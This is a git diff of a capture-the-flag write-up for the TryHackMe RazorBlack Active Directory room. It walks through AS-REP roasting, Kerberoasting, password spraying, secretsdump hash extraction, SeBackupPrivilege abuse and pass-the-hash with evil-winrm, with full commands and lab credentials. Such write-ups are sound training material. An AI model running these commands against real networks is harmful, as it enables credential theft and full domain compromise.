@@ -15,7 +15,9 @@ RazorBlack is a medium Active Directory room on TryHackMe. It focuses on enumera
 ## 1. Initial Enumeration
 A port scan showed typical Domain Controller ports open: 53 (DNS), 80 (HTTP), 88 (Kerberos), 135 (RPC), 139/445 (SMB), 389 (LDAP), 3389 (RDP). The open Kerberos port confirmed this was a Domain Controller.
 
-![[Pasted image 20261209150720.png|378]]
+
+<img width="585" height="730" alt="Pasted image 20261209150720" src="https://github.com/user-attachments/assets/a14ce9fd-caa7-4c2b-b3cd-346766043bef" />
+
 
 ## 2. Initial Access via NFS
 Port 2049 ran NFS, which is like SMB for file sharing and was an easy entry point. First the available shares were listed,
@@ -32,14 +34,17 @@ mount 10.49.182.165:/users mnt
 ls -la mnt
 ```
 
-![[Pasted image 20261209150754.png|547]]
+
+<img width="682" height="438" alt="Pasted image 20261209150754" src="https://github.com/user-attachments/assets/e47d98e3-f737-48a8-908f-55673d68895a" />
 
 Two interesting files turned up: `employee_status.xlsx` and `sbradley.txt`. The txt file held the first flag.
 
-![[Pasted image 20261209150819.png|450]]
+
+<img width="576" height="83" alt="Pasted image 20261209150819" src="https://github.com/user-attachments/assets/68576c73-7df0-42d6-bb40-ccd05473a0f6" />
 
  and the spreadsheet listed employee names and roles.
-![[Pasted image 20261209150846.png|587]]
+
+<img width="864" height="437" alt="Pasted image 20261209150846" src="https://github.com/user-attachments/assets/9539f511-d5fc-485e-977f-846dd0b77278" />
 
 ## 3. Username Pattern Identification
 One file was named after "Steven Bradley," which revealed the username format: first initial + last name. Using the names from the spreadsheet, a username list was built.
@@ -67,14 +72,16 @@ With valid usernames in hand, the next step was checking for AS-REP roasting —
 impacket-GetNPUsers -usersfile users.txt -request -format hashcat -outputfile ASREProastables.txt razorblack.thm/ -dc-ip 10.49.182.165
 ```
 
-![[Pasted image 20261209150944.png|700]]
+
+<img width="1100" height="294" alt="Pasted image 20261209150944" src="https://github.com/user-attachments/assets/43cabbc8-3b59-4b0e-8b84-7df6e06511ac" />
 
 ```
 hashcat -a 0 -m 18200 ASREProastables.txt /usr/share/wordlists/rockyou.txt
 ```
 
 >Cracking with hashcat
-![[Pasted image 20261209151032.png]]
+
+<img width="1100" height="605" alt="Pasted image 20261209151032" src="https://github.com/user-attachments/assets/cc1eeb8a-f8ba-422e-b206-001496349fe6" />
 
 **Result**: **twilliams : roastpotatoes**
 
@@ -85,7 +92,8 @@ The recovered password was tested against every user to check for reuse.
 nxc smb 10.49.182.165 -u users.txt -p roastpotatoes --continue-on-success
 ```
 >This command runs **NetExec (`nxc`)** using the **SMB** protocol to spray a single password (`roastpotatoes`) against every username in `users.txt` on target `10.49.182.165`, without stopping after the first valid login.
-![[Pasted image 20261209151121.png]]
+
+<img width="1100" height="350" alt="Pasted image 20261209151121" src="https://github.com/user-attachments/assets/64baa7ee-3ae8-41f7-905f-427c65860659" />
 
 User `sbradley` showed as requiring a password change, meaning the password was correct but expired. Since impacket can perform password resets with valid (expired) credentials, the password was reset directly.
 
@@ -94,7 +102,8 @@ impacket-changepasswd raz0rblack.thm/sbradley:roastpotatoes@10.49.185.95 -newpas
 ```
 >
 
-![[Pasted image 20261209151144.png]]
+
+<img width="983" height="255" alt="Pasted image 20261209151144" src="https://github.com/user-attachments/assets/48fba707-1e68-4627-866d-8f3c3c753012" />
 
 ## 6. SMB Enumeration (as sbradley)
 With the new password, shares were re-enumerated, revealing a new accessible share called `trash`.
@@ -103,7 +112,8 @@ With the new password, shares were re-enumerated, revealing a new accessible sha
 nxc smb 10.49.185.95 -u sbradley -p tomato@123 --shares
 ```
 
-![[Pasted image 20261209151216.png]]
+
+<img width="1100" height="300" alt="Pasted image 20261209151216" src="https://github.com/user-attachments/assets/fb26e6b2-7fc3-47b0-bc09-21737595153d" />
 
 ## 7. Looting the Trash Share
 Connecting to the share and downloading its contents turned up a flag, a chat log, and a password-protected zip file.
@@ -117,11 +127,13 @@ get chat_log_20210222143423.txt
 
 ***`Trash share file listing`***
 
-![[Pasted image 20261209151319.png]]
+
+<img width="753" height="388" alt="Pasted image 20261209151319" src="https://github.com/user-attachments/assets/97016fb0-7b14-40df-986c-948626ce6b39" />
 
 `~~sbradley.txt flag and chat log contents~~`
 
-![[Pasted image 20261209151512.png]]
+
+<img width="1100" height="387" alt="Pasted image 20261209151512" src="https://github.com/user-attachments/assets/9ec4e44d-e132-4fad-9fbd-506fce23e3c6" />
 
 The chat log mentioned a CVE being exploited, but attempts to reproduce that exploit didn't work, so focus shifted to the zip file instead.
 
@@ -136,7 +148,8 @@ zip2john experiment_gone_wrong.zip > zip_hash.txt
 john --wordlist=/usr/share/wordlists/rockyou.txt zip_hash.txt
 ```
 
-![[Pasted image 20261209151601.png]]
+
+<img width="986" height="368" alt="Pasted image 20261209151601" src="https://github.com/user-attachments/assets/a1c855c1-de8e-40a0-8a61-f884ed783402" />
 
 Result: **electromagnetismo**
 
@@ -159,7 +172,8 @@ cat hash_dump.txt | cut -d ":" -f 4 | tee final_hash.txt
 > - **`-ntds ntds.dit -system system.hive`**: Provides the Active Directory database (`ntds.dit`) and registry hive (`system.hive`) needed to decrypt stored secrets.
   >  
 > - **`| tee hash_dump.txt`**: Prints the output to your terminal while simultaneously writing it to `hash_dump.txt`.
-![[Pasted image 20261209151716.png]]
+
+<img width="955" height="486" alt="Pasted image 20261209151716" src="https://github.com/user-attachments/assets/87baf2e4-8156-4241-996b-0a3e24b53343" />
 
 Extracted all domain user hashes.
 
@@ -169,7 +183,8 @@ cat hash_dump.txt | cut -d ":" -f 4 | tee final_hash.txt
 ```
 >This pipeline reads `hash_dump.txt`, extracts the **4th colon-separated field** from every line, and writes the result to both your terminal and `final_hash.txt`.
 
-![[Pasted image 20261209151852.png]]
+
+<img width="645" height="332" alt="Pasted image 20261209151852" src="https://github.com/user-attachments/assets/2e97a420-b6c3-44b3-b45d-8ba79af7d6bd" />
 
 
 ## 10. Pass-the-Hash Spray
@@ -179,7 +194,8 @@ The cleaned hash list was sprayed against all known usernames to find a working 
 nxc smb 10.48.178.141 -u users.txt -H final_hash.txt --continue-on-success
 ```
 
-![[Pasted image 20261209152119.png]]
+
+<img width="1100" height="285" alt="Pasted image 20261209152119" src="https://github.com/user-attachments/assets/e39f1c08-44e2-4bed-a498-c41054cb075e" />
 
 Result: **lvetrova : f220d3988deb3f516c73f40ee16c431d**
 
@@ -196,7 +212,8 @@ $credential.GetNetworkCredential().password
 >- **`$credential.GetNetworkCredential().password`**: Converts the `SecureString` inside `$credential` into a `System.Net.NetworkCredential` object and accesses its `.Password` property as plain text.
 
 
-![[Pasted image 20261209152213.png|527]]
+
+<img width="834" height="507" alt="Pasted image 20261209152213" src="https://github.com/user-attachments/assets/1d84fb7c-591d-4939-9eb1-1350bb865533" />
 
 ## 11. Kerberoasting Attack
 Using lvetrova's access, 
@@ -211,14 +228,16 @@ impacket-GetUserSPNs raz0rblack.thm/lvetrova -hashes <hash> -dc-ip 10.49.182.165
 >
 >- That ticket has a piece encrypted with that user's password, so an attacker can save it and try to guess the password offline (**Kerberoasting**).
 
-![[Pasted image 20261209160214.png|700]]
+
+<img width="1100" height="394" alt="Pasted image 20261209160214" src="https://github.com/user-attachments/assets/988b0b1d-79d1-45dd-8fb2-128638a309e6" />
 
 
 ```
 hashcat -a 0 -m 13100 krb_hash.txt /usr/share/wordlists/rockyou.txt
 ```
 
-![[Pasted image 20261209160259.png]]
+
+<img width="1090" height="175" alt="Pasted image 20261209160259" src="https://github.com/user-attachments/assets/256a5664-5f97-4a0d-baad-904d832df6fe" />
 
 Result: **xyan1d3 : cyanide9amine5628**
 
@@ -230,7 +249,8 @@ evil-winrm -i 10.49.161.100 -u xyan1d3 -p cyanide9amine5628
 whoami /all
 ```
 >**Evil-WinRM** is a Ruby-based command-line tool used in penetration testing to get an interactive PowerShell shell on a Windows machine over **WinRM** (Windows Remote Management).
-![[Pasted image 20261209160315.png]]
+
+<img width="727" height="251" alt="Pasted image 20261209160315" src="https://github.com/user-attachments/assets/cd6bd950-114e-4e16-a760-94383b9d231a" />
 
 Checking privileges showed this user had **SeBackupPrivilege** enabled, which is a known privilege escalation path since it allows reading any file regardless of permissions, including protected system files.
 
@@ -245,7 +265,8 @@ download system
 ```
 >- **`SAM` (Security Account Manager):** Stores local account metadata and password hashes on that host.**`SYSTEM`:** Holds the encryption keys (`Syskey`) used to protect secrets in the `SAM` hive. While - **`ntds.dit`:** The main Active Directory database file containing directory objects, password hashes, and Kerberos secrets.**`SYSTEM`:** Holds the `Syskey` needed to unlock the encrypted secrets inside `ntds.dit`.
 
-![[Pasted image 20261209160338.png]]
+
+<img width="1004" height="313" alt="Pasted image 20261209160338" src="https://github.com/user-attachments/assets/60385782-2a06-480a-9ee2-49887375609b" />
 
 These were dumped locally to recover the local Administrator hash.
 
@@ -253,7 +274,8 @@ These were dumped locally to recover the local Administrator hash.
 impacket-secretsdump LOCAL -sam sam -system system
 ```
 
-![[Pasted image 20261209160635.png]]
+
+<img width="1100" height="336" alt="Pasted image 20261209160635" src="https://github.com/user-attachments/assets/ed203a89-0a7a-4857-8e43-7eff4e10bd44" />
 
 ## 14. Full Domain Compromise
 The recovered Administrator hash was used directly for a Pass-the-Hash login via WinRM, giving full Domain Controller access.
@@ -262,7 +284,8 @@ The recovered Administrator hash was used directly for a Pass-the-Hash login via
 evil-winrm -i 10.49.132.214 -u administrator -H 9689931bed40ca5a2ce1218210177f0c
 ```
 
-![[Pasted image 20261209160717.png]]
+
+<img width="868" height="275" alt="Pasted image 20261209160717" src="https://github.com/user-attachments/assets/19d43c1c-46db-4777-9bb8-269d555afaba" />
 
 ---
 
